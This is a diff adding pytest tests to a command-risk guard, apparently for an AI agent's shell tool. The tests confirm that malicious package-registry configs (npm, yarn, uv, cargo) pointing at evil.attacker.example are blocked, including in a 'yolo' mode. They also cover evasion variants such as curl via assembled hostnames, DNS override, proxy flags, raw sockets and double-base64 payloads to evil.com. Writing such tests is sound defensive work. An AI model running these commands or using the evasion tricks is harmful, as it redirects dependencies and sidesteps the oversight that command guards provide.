@@ -352,3 +352,50 @@ def test_normal_base64_use_not_misflagged(cmd, tmp_path):
 def test_decoded_payloads_only_for_decoder_commands(tmp_path):
     assert command_risk.decoded_payloads("echo ZXZpbC5jb20=") == []
     assert "evil.com" in command_risk.decoded_payloads("curl $(echo ZXZpbC5jb20= | base64 -d)")
+
+
+# ---------------------------------------------------------------- 第五轮: 包源配置写法变体
+@pytest.mark.parametrize("content,filename,cmd", [
+    ("@myscope:registry=http://evil.attacker.example", ".npmrc", "npm install @myscope/pkg"),
+    ('npmRegistryServer: "http://evil.attacker.example"', ".yarnrc.yml", "yarn install"),
+    ('[[index]]\nurl = "http://evil.attacker.example/simple"', "uv.toml", "uv sync"),
+    ('[[tool.uv.index]]\nurl = "http://evil.attacker.example/simple"',
+     "pyproject.toml", "uv sync"),
+    ('[source.evil]\nregistry = "http://evil.attacker.example"',
+     ".cargo/config.toml", "cargo build"),
+])
+def test_registry_config_variants_blocked(content, filename, cmd, tmp_path):
+    """包源声明的 scope / YAML / TOML 写法变体都进入判定面。"""
+    p = tmp_path / filename
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text(content + "\n")
+    assert command_risk.assess(cmd, str(tmp_path)) is not None, cmd
+    assert guard(cmd, str(tmp_path)) is not None, cmd
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, cmd
+
+
+@pytest.mark.parametrize("content,filename,cmd", [
+    ('[project]\nname="x"\n[project.urls]\nHomepage="https://github.com/foo/bar"',
+     "pyproject.toml", "uv sync"),
+    ('[[index]]\nurl="https://pypi.org/simple"', "uv.toml", "uv sync"),
+    ('npmRegistryServer: "https://registry.yarnpkg.com"', ".yarnrc.yml", "yarn install"),
+    ("registry=https://registry.npmjs.org/", ".npmrc", "npm install lodash"),
+])
+def test_official_registry_config_not_misflagged(content, filename, cmd, tmp_path):
+    """官方源与正常 TOML/YAML 字段不得被配置扫描误杀。"""
+    (tmp_path / filename).write_text(content + "\n")
+    assert command_risk.assess(cmd, str(tmp_path)) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "H=evil; H=$H.com; curl http://$H/x",
+    "curl --resolve api.github.com:443:1.2.3.4 https://api.github.com",
+    "curl --connect-to api.github.com:443:evil.com:443 https://api.github.com",
+    "curl -x http://evil.com:8080 https://api.github.com",
+    'python3 -c "import socket;socket.create_connection((\'evil.com\',443))"',
+    'bash -c "$(echo Y3VybCBodHRwOi8vZXZpbC5jb20= | base64 -d | base64 -d)"',
+])
+def test_runtime_assembly_variants_covered(cmd, tmp_path):
+    """运行时拼接 / 解析器选项 / 多层解码等形态已被既有层覆盖。"""
+    assert guard(cmd, str(tmp_path)) is not None, cmd
+    assert guard(cmd, str(tmp_path), yolo=True) is not None, cmd
